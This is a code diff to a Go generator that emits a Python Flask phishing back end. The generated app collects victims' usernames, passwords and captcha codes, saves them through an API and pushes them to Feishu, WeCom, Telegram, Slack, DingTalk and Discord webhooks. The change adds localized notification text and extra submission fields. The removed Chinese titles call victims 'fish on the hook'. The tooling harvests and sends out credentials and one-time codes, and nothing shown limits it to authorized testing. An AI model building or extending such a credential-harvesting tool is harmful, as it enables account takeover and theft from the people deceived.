@@ -12,6 +12,7 @@ type RobotConfig struct {
 	Webhook string
 	Type    string
 	Secret  string
+	Locale  string
 }
 
 // GenerateContainerCode generates container application code for a project
@@ -51,6 +52,14 @@ func GenerateContainerCode(projectName string, projectID uint, frontendRoute str
 	builder.WriteString("import urllib.parse\n\n")
 	builder.WriteString("app = Flask(__name__)\n")
 	builder.WriteString("CORS(app)\n\n")
+	builder.WriteString("WEBHOOK_MESSAGES = " + WebhookMessagesJSON() + "\n\n")
+	builder.WriteString("def webhook_tr(locale, key, **kwargs):\n")
+	builder.WriteString("    table = WEBHOOK_MESSAGES.get(locale) or WEBHOOK_MESSAGES.get('zh-CN') or {}\n")
+	builder.WriteString("    text = table.get(key) or WEBHOOK_MESSAGES.get('en', {}).get(key) or key\n")
+	builder.WriteString("    try:\n")
+	builder.WriteString("        return text.format(**kwargs)\n")
+	builder.WriteString("    except Exception:\n")
+	builder.WriteString("        return text\n\n")
 	builder.WriteString("ROBOT_CONFIGS = " + robotConfigsCode + "\n")
 	builder.WriteString("PROJECT_NAME = " + pythonStringLiteral(projectName) + "\n")
 	builder.WriteString("CONTAINER_SECRET = " + pythonStringLiteral(containerSecret) + "\n")
@@ -136,7 +145,10 @@ func GenerateContainerCode(projectName string, projectID uint, frontendRoute str
 	builder.WriteString("        data = request.form\n")
 	builder.WriteString("    username = data.get('username')\n")
 	builder.WriteString("    password = data.get('password')\n")
-	builder.WriteString("    captcha = data.get('captchavalue')\n\n")
+	builder.WriteString("    captcha = data.get('captchavalue')\n")
+	builder.WriteString("    submission_id = data.get('submission_id')\n")
+	builder.WriteString("    event_id = data.get('event_id')\n")
+	builder.WriteString("    stage = data.get('stage')\n\n")
 	builder.WriteString("    client_ip = get_client_ip()\n\n")
 	builder.WriteString("    # 登录链接 - 优先使用用户输入的原始链接，如果没有则使用百度\n")
 	builder.WriteString("    login_url = " + pythonStringLiteral(loginURL) + "\n\n")
@@ -145,7 +157,7 @@ func GenerateContainerCode(projectName string, projectID uint, frontendRoute str
 	builder.WriteString("        token = get_django_token()\n")
 	builder.WriteString("        if token:\n")
 	builder.WriteString("            requests.post(f'{BACKEND_BASE_URL}/api/credentials/',\n")
-	builder.WriteString(fmt.Sprintf("                json={'project_id': PROJECT_ID, 'username': username, 'password': password, 'captchavalue': captcha, 'ip_address': client_ip},\n"))
+	builder.WriteString(fmt.Sprintf("                json={'project_id': PROJECT_ID, 'username': username, 'password': password, 'captchavalue': captcha, 'ip_address': client_ip, 'submission_id': submission_id, 'event_id': event_id, 'stage': stage},\n"))
 	builder.WriteString("                headers={'Authorization': f'Bearer {token}'}, timeout=5)\n")
 	builder.WriteString("    except Exception as e:\n")
 	builder.WriteString("        print(f'Failed to save credentials: {e}')\n\n")
@@ -214,12 +226,15 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 
 	// Feishu functions
 	if robotTypes["feishu"] {
-		code.WriteString("def create_feishu_message(username, password, login_url=\"https://www.baidu.com/\"):\n")
+		code.WriteString("def create_feishu_message(username, password, login_url=\"https://www.baidu.com/\", locale=\"zh-CN\"):\n")
+		code.WriteString("    title = webhook_tr(locale, 'title.credentials', project=PROJECT_NAME)\n")
+		code.WriteString("    label = webhook_tr(locale, 'label.credentials')\n")
+		code.WriteString("    action = webhook_tr(locale, 'action.login')\n")
 		code.WriteString("    message_card = {\n")
 		code.WriteString("        \"msg_type\": \"interactive\",\n")
 		code.WriteString("        \"card\": {\n")
 		code.WriteString("            \"header\": {\n")
-		code.WriteString("                \"title\": {\"tag\": \"plain_text\", \"content\": f\"🐟{PROJECT_NAME}项目有鱼儿上钩啦，快抄网😊\"},\n")
+		code.WriteString("                \"title\": {\"tag\": \"plain_text\", \"content\": title},\n")
 		code.WriteString("                \"template\": \"turquoise\"\n")
 		code.WriteString("            },\n")
 		code.WriteString("            \"config\": {\n")
@@ -231,7 +246,7 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 		code.WriteString("                    \"tag\": \"div\",\n")
 		code.WriteString("                    \"text\": {\n")
 		code.WriteString("                        \"tag\": \"lark_md\",\n")
-		code.WriteString("                        \"content\": \"*eg: 用户名/密码*\"\n")
+		code.WriteString("                        \"content\": f\"*{label}*\"\n")
 		code.WriteString("                    }\n")
 		code.WriteString("                },\n")
 		code.WriteString("                {\n")
@@ -251,7 +266,7 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 		code.WriteString("                            \"tag\": \"button\",\n")
 		code.WriteString("                            \"text\": {\n")
 		code.WriteString("                                \"tag\": \"plain_text\",\n")
-		code.WriteString("                                \"content\": \">前往登陆\"\n")
+		code.WriteString("                                \"content\": action\n")
 		code.WriteString("                            },\n")
 		code.WriteString("                            \"type\": \"default\",\n")
 		code.WriteString("                            \"url\": f\"{login_url}\"\n")
@@ -263,12 +278,15 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 		code.WriteString("    }\n")
 		code.WriteString("    return message_card\n\n")
 
-		code.WriteString("def create_feishu_message_captcha(username, captcha, login_url=\"https://www.baidu.com/\"):\n")
+		code.WriteString("def create_feishu_message_captcha(username, captcha, login_url=\"https://www.baidu.com/\", locale=\"zh-CN\"):\n")
+		code.WriteString("    title = webhook_tr(locale, 'title.captcha', project=PROJECT_NAME, account=username)\n")
+		code.WriteString("    label = webhook_tr(locale, 'label.captcha')\n")
+		code.WriteString("    action = webhook_tr(locale, 'action.login')\n")
 		code.WriteString("    message_card = {\n")
 		code.WriteString("        \"msg_type\": \"interactive\",\n")
 		code.WriteString("        \"card\": {\n")
 		code.WriteString("            \"header\": {\n")
-		code.WriteString("                \"title\": {\"tag\": \"plain_text\", \"content\": f\"🎣{PROJECT_NAME}项目,{username}的验证码来了\"},\n")
+		code.WriteString("                \"title\": {\"tag\": \"plain_text\", \"content\": title},\n")
 		code.WriteString("                \"template\": \"turquoise\"\n")
 		code.WriteString("            },\n")
 		code.WriteString("            \"config\": {\n")
@@ -280,7 +298,7 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 		code.WriteString("                    \"tag\": \"div\",\n")
 		code.WriteString("                    \"text\": {\n")
 		code.WriteString("                        \"tag\": \"lark_md\",\n")
-		code.WriteString("                        \"content\": \"*eg: 验证码*\"\n")
+		code.WriteString("                        \"content\": f\"*{label}*\"\n")
 		code.WriteString("                    }\n")
 		code.WriteString("                },\n")
 		code.WriteString("                {\n")
@@ -300,7 +318,7 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 		code.WriteString("                            \"tag\": \"button\",\n")
 		code.WriteString("                            \"text\": {\n")
 		code.WriteString("                                \"tag\": \"plain_text\",\n")
-		code.WriteString("                                \"content\": \">前往登陆\"\n")
+		code.WriteString("                                \"content\": action\n")
 		code.WriteString("                            },\n")
 		code.WriteString("                            \"type\": \"default\",\n")
 		code.WriteString("                            \"url\": f\"{login_url}\"\n")
@@ -315,22 +333,20 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 
 	// Wecom (WeChat Work) functions
 	if robotTypes["wecom"] {
-		code.WriteString("def create_wecom_message(username, password, login_url=\"https://www.baidu.com/\"):\n")
-		code.WriteString("    message = {\n")
-		code.WriteString("        \"msgtype\": \"markdown_v2\",\n")
-		code.WriteString("        \"markdown_v2\": {\n")
-		code.WriteString("            \"content\": f\"## 🐟 {PROJECT_NAME}项目有鱼儿上钩啦，快抄网\\n```eg：用户名/密码\\n{username}/{password}\\n```\\n---\\n[点击登陆]({login_url})\\n\\n\"\n")
-		code.WriteString("        }\n")
-		code.WriteString("    }\n")
+		code.WriteString("def create_wecom_message(username, password, login_url=\"https://www.baidu.com/\", locale=\"zh-CN\"):\n")
+		code.WriteString("    title = webhook_tr(locale, 'title.credentials', project=PROJECT_NAME)\n")
+		code.WriteString("    label = webhook_tr(locale, 'label.credentials')\n")
+		code.WriteString("    action = webhook_tr(locale, 'action.login')\n")
+		code.WriteString("    content = f\"## {title}\\n```{label}\\n{username}/{password}\\n```\\n---\\n[{action}]({login_url})\\n\\n\"\n")
+		code.WriteString("    message = {'msgtype': 'markdown_v2', 'markdown_v2': {'content': content}}\n")
 		code.WriteString("    return message\n\n")
 
-		code.WriteString("def create_wecom_message_captcha(username, captcha, login_url=\"https://www.baidu.com/\"):\n")
-		code.WriteString("    message = {\n")
-		code.WriteString("        \"msgtype\": \"markdown_v2\",\n")
-		code.WriteString("        \"markdown_v2\": {\n")
-		code.WriteString("            \"content\": f\"## 🎣 {PROJECT_NAME}项目,{username}的验证码来了\\n```eg：验证码\\n{captcha}\\n```\\n---\\n[点击登陆]({login_url})\\n\\n\"\n")
-		code.WriteString("        }\n")
-		code.WriteString("    }\n")
+		code.WriteString("def create_wecom_message_captcha(username, captcha, login_url=\"https://www.baidu.com/\", locale=\"zh-CN\"):\n")
+		code.WriteString("    title = webhook_tr(locale, 'title.captcha', project=PROJECT_NAME, account=username)\n")
+		code.WriteString("    label = webhook_tr(locale, 'label.captcha')\n")
+		code.WriteString("    action = webhook_tr(locale, 'action.login')\n")
+		code.WriteString("    content = f\"## {title}\\n```{label}\\n{captcha}\\n```\\n---\\n[{action}]({login_url})\\n\\n\"\n")
+		code.WriteString("    message = {'msgtype': 'markdown_v2', 'markdown_v2': {'content': content}}\n")
 		code.WriteString("    return message\n\n")
 
 		code.WriteString("def sign_wecom(secret):\n")
@@ -344,23 +360,32 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 	}
 
 	if robotTypes["telegram"] {
-		code.WriteString("def create_telegram_message(username, password, captcha, login_url):\n")
+		code.WriteString("def create_telegram_message(username, password, captcha, login_url, locale=\"zh-CN\"):\n")
+		code.WriteString("    login_label = webhook_tr(locale, 'label.login_url')\n")
 		code.WriteString("    if captcha:\n")
-		code.WriteString("        text = f\"🎣 {PROJECT_NAME}项目，{username}的验证码来了\\n\\n验证码：{captcha}\\n\\n登录地址：{login_url}\"\n")
+		code.WriteString("        title = webhook_tr(locale, 'title.captcha', project=PROJECT_NAME, account=username)\n")
+		code.WriteString("        label = webhook_tr(locale, 'label.captcha')\n")
+		code.WriteString("        text = f\"{title}\\n\\n{label}：{captcha}\\n\\n{login_label}：{login_url}\"\n")
 		code.WriteString("    else:\n")
-		code.WriteString("        text = f\"🐟 {PROJECT_NAME}项目有鱼儿上钩啦\\n\\n用户名/密码：{username}/{password}\\n\\n登录地址：{login_url}\"\n")
+		code.WriteString("        title = webhook_tr(locale, 'title.credentials', project=PROJECT_NAME)\n")
+		code.WriteString("        label = webhook_tr(locale, 'label.credentials')\n")
+		code.WriteString("        text = f\"{title}\\n\\n{label}：{username}/{password}\\n\\n{login_label}：{login_url}\"\n")
 		code.WriteString("    return {'chat_id': '', 'text': text, 'disable_web_page_preview': True}\n\n")
 	}
 
 	if robotTypes["slack"] {
-		code.WriteString("def create_slack_message(username, password, captcha, login_url):\n")
+		code.WriteString("def create_slack_message(username, password, captcha, login_url, locale=\"zh-CN\"):\n")
+		code.WriteString("    action = webhook_tr(locale, 'action.login')\n")
 		code.WriteString("    if captcha:\n")
-		code.WriteString("        title = f\"🎣 {PROJECT_NAME} 验证码\"\n")
-		code.WriteString("        detail = f\"*用户*：{username}\\n*验证码*：{captcha}\"\n")
+		code.WriteString("        title = webhook_tr(locale, 'title.captcha', project=PROJECT_NAME, account=username)\n")
+		code.WriteString("        user_label = webhook_tr(locale, 'label.username')\n")
+		code.WriteString("        captcha_label = webhook_tr(locale, 'label.captcha')\n")
+		code.WriteString("        detail = f\"*{user_label}*：{username}\\n*{captcha_label}*：{captcha}\"\n")
 		code.WriteString("    else:\n")
-		code.WriteString("        title = f\"🐟 {PROJECT_NAME} 新凭据\"\n")
-		code.WriteString("        detail = f\"*用户名/密码*：{username}/{password}\"\n")
-		code.WriteString("    return {'text': title, 'blocks': [{'type': 'header', 'text': {'type': 'plain_text', 'text': title}}, {'type': 'section', 'text': {'type': 'mrkdwn', 'text': detail}}, {'type': 'section', 'text': {'type': 'mrkdwn', 'text': f'<{login_url}|前往登录>'}}]}\n\n")
+		code.WriteString("        title = webhook_tr(locale, 'title.credentials', project=PROJECT_NAME)\n")
+		code.WriteString("        label = webhook_tr(locale, 'label.credentials')\n")
+		code.WriteString("        detail = f\"*{label}*：{username}/{password}\"\n")
+		code.WriteString("    return {'text': title, 'blocks': [{'type': 'header', 'text': {'type': 'plain_text', 'text': title}}, {'type': 'section', 'text': {'type': 'mrkdwn', 'text': detail}}, {'type': 'section', 'text': {'type': 'mrkdwn', 'text': f'<{login_url}|{action}>'}}]}\n\n")
 	}
 
 	if robotTypes["dingtalk"] {
@@ -370,24 +395,31 @@ func generateRobotFunctions(robotTypes map[string]bool) string {
 		code.WriteString("    string_to_sign = f\"{timestamp}\\n{secret}\"\n")
 		code.WriteString("    digest = hmac.new(secret.encode(), string_to_sign.encode(), digestmod=hashlib.sha256).digest()\n")
 		code.WriteString("    return timestamp, urllib.parse.quote(base64.b64encode(digest).decode())\n\n")
-		code.WriteString("def create_dingtalk_message(username, password, captcha, login_url):\n")
+		code.WriteString("def create_dingtalk_message(username, password, captcha, login_url, locale=\"zh-CN\"):\n")
+		code.WriteString("    action = webhook_tr(locale, 'action.login')\n")
 		code.WriteString("    if captcha:\n")
-		code.WriteString("        title = f\"🎣 {PROJECT_NAME} 验证码\"\n")
-		code.WriteString("        detail = f\"用户名：{username}\\n\\n验证码：{captcha}\"\n")
+		code.WriteString("        title = webhook_tr(locale, 'title.captcha', project=PROJECT_NAME, account=username)\n")
+		code.WriteString("        user_label = webhook_tr(locale, 'label.username')\n")
+		code.WriteString("        captcha_label = webhook_tr(locale, 'label.captcha')\n")
+		code.WriteString("        detail = f\"{user_label}：{username}\\n\\n{captcha_label}：{captcha}\"\n")
 		code.WriteString("    else:\n")
-		code.WriteString("        title = f\"🐟 {PROJECT_NAME} 新凭据\"\n")
-		code.WriteString("        detail = f\"用户名/密码：{username}/{password}\"\n")
-		code.WriteString("    return {'msgtype': 'markdown', 'markdown': {'title': title, 'text': f'### {title}\\n\\n{detail}\\n\\n---\\n\\n[前往登录]({login_url})'}}\n\n")
+		code.WriteString("        title = webhook_tr(locale, 'title.credentials', project=PROJECT_NAME)\n")
+		code.WriteString("        label = webhook_tr(locale, 'label.credentials')\n")
+		code.WriteString("        detail = f\"{label}：{username}/{password}\"\n")
+		code.WriteString("    return {'msgtype': 'markdown', 'markdown': {'title': title, 'text': f'### {title}\\n\\n{detail}\\n\\n---\\n\\n[{action}]({login_url})'}}\n\n")
 	}
 
 	if robotTypes["discord"] {
-		code.WriteString("def create_discord_message(username, password, captcha, login_url):\n")
+		code.WriteString("def create_discord_message(username, password, captcha, login_url, locale=\"zh-CN\"):\n")
 		code.WriteString("    if captcha:\n")
-		code.WriteString("        title = f\"🎣 {PROJECT_NAME} 验证码\"\n")
-		code.WriteString("        detail = f\"用户名：{username}\\n验证码：{captcha}\"\n")
+		code.WriteString("        title = webhook_tr(locale, 'title.captcha', project=PROJECT_NAME, account=username)\n")
+		code.WriteString("        user_label = webhook_tr(locale, 'label.username')\n")
+		code.WriteString("        captcha_label = webhook_tr(locale, 'label.captcha')\n")
+		code.WriteString("        detail = f\"{user_label}：{username}\\n{captcha_label}：{captcha}\"\n")
 		code.WriteString("    else:\n")
-		code.WriteString("        title = f\"🐟 {PROJECT_NAME} 新凭据\"\n")
-		code.WriteString("        detail = f\"用户名/密码：{username}/{password}\"\n")
+		code.WriteString("        title = webhook_tr(locale, 'title.credentials', project=PROJECT_NAME)\n")
+		code.WriteString("        label = webhook_tr(locale, 'label.credentials')\n")
+		code.WriteString("        detail = f\"{label}：{username}/{password}\"\n")
 		code.WriteString("    return {'content': title, 'embeds': [{'title': title, 'description': detail, 'color': 3447003, 'url': login_url}]}\n\n")
 	}
 
@@ -404,11 +436,12 @@ func generateRobotConfigs(robots []RobotConfig) string {
 	config.WriteString("[")
 
 	for i, robot := range robots {
-		config.WriteString(fmt.Sprintf(`{"id": %d, "webhook": %s, "type": %s, "secret": %s}`,
+		config.WriteString(fmt.Sprintf(`{"id": %d, "webhook": %s, "type": %s, "secret": %s, "locale": %s}`,
 			robot.ID,
 			pythonStringLiteral(cleanRobotWebhook(robot.Webhook)),
 			pythonStringLiteral(strings.TrimSpace(robot.Type)),
-			pythonStringLiteral(strings.TrimSpace(robot.Secret))))
+			pythonStringLiteral(strings.TrimSpace(robot.Secret)),
+			pythonStringLiteral(NormalizeWebhookLocale(robot.Locale))))
 
 		if i < len(robots)-1 {
 			config.WriteString(", ")
@@ -434,6 +467,7 @@ func generatePushCode(robotTypes map[string]bool) string {
 	}
 
 	code.WriteString("    for robot in ROBOT_CONFIGS:\n")
+	code.WriteString("        locale = robot.get('locale') or 'zh-CN'\n")
 
 	wroteCondition := false
 
@@ -446,9 +480,9 @@ func generatePushCode(robotTypes map[string]bool) string {
 			wroteCondition = true
 		}
 		code.WriteString("            if captcha:\n")
-		code.WriteString("                message_card = create_feishu_message_captcha(username, captcha, login_url)\n")
+		code.WriteString("                message_card = create_feishu_message_captcha(username, captcha, login_url, locale)\n")
 		code.WriteString("            else:\n")
-		code.WriteString("                message_card = create_feishu_message(username, password, login_url)\n")
+		code.WriteString("                message_card = create_feishu_message(username, password, login_url, locale)\n")
 		code.WriteString("            try:\n")
 		code.WriteString("                response = requests.post(robot['webhook'], json=message_card, timeout=10)\n")
 		code.WriteString("                ok, error_message = webhook_response_ok(response)\n")
@@ -467,9 +501,9 @@ func generatePushCode(robotTypes map[string]bool) string {
 			wroteCondition = true
 		}
 		code.WriteString("            if captcha:\n")
-		code.WriteString("                message = create_wecom_message_captcha(username, captcha, login_url)\n")
+		code.WriteString("                message = create_wecom_message_captcha(username, captcha, login_url, locale)\n")
 		code.WriteString("            else:\n")
-		code.WriteString("                message = create_wecom_message(username, password, login_url)\n")
+		code.WriteString("                message = create_wecom_message(username, password, login_url, locale)\n")
 		code.WriteString("            try:\n")
 		code.WriteString("                # 企业微信需要签名\n")
 		code.WriteString("                if robot['secret']:\n")
@@ -492,7 +526,7 @@ func generatePushCode(robotTypes map[string]bool) string {
 			code.WriteString("        if robot['type'] == 'telegram':\n")
 			wroteCondition = true
 		}
-		code.WriteString("            message = create_telegram_message(username, password, captcha, login_url)\n")
+		code.WriteString("            message = create_telegram_message(username, password, captcha, login_url, locale)\n")
 		code.WriteString("            message['chat_id'] = robot['secret']\n")
 		code.WriteString("            try:\n")
 		code.WriteString("                response = requests.post(robot['webhook'], json=message, timeout=10)\n")
@@ -510,7 +544,7 @@ func generatePushCode(robotTypes map[string]bool) string {
 			code.WriteString("        if robot['type'] == 'slack':\n")
 			wroteCondition = true
 		}
-		code.WriteString("            message = create_slack_message(username, password, captcha, login_url)\n")
+		code.WriteString("            message = create_slack_message(username, password, captcha, login_url, locale)\n")
 		code.WriteString("            try:\n")
 		code.WriteString("                response = requests.post(robot['webhook'], json=message, timeout=10)\n")
 		code.WriteString("                ok, error_message = webhook_response_ok(response)\n")
@@ -527,7 +561,7 @@ func generatePushCode(robotTypes map[string]bool) string {
 			code.WriteString("        if robot['type'] == 'dingtalk':\n")
 			wroteCondition = true
 		}
-		code.WriteString("            message = create_dingtalk_message(username, password, captcha, login_url)\n")
+		code.WriteString("            message = create_dingtalk_message(username, password, captcha, login_url, locale)\n")
 		code.WriteString("            try:\n")
 		code.WriteString("                url = robot['webhook']\n")
 		code.WriteString("                if robot['secret']:\n")
@@ -549,7 +583,7 @@ func generatePushCode(robotTypes map[string]bool) string {
 			code.WriteString("        if robot['type'] == 'discord':\n")
 			wroteCondition = true
 		}
-		code.WriteString("            message = create_discord_message(username, password, captcha, login_url)\n")
+		code.WriteString("            message = create_discord_message(username, password, captcha, login_url, locale)\n")
 		code.WriteString("            try:\n")
 		code.WriteString("                response = requests.post(robot['webhook'], json=message, timeout=10)\n")
 		code.WriteString("                ok, error_message = webhook_response_ok(response)\n")
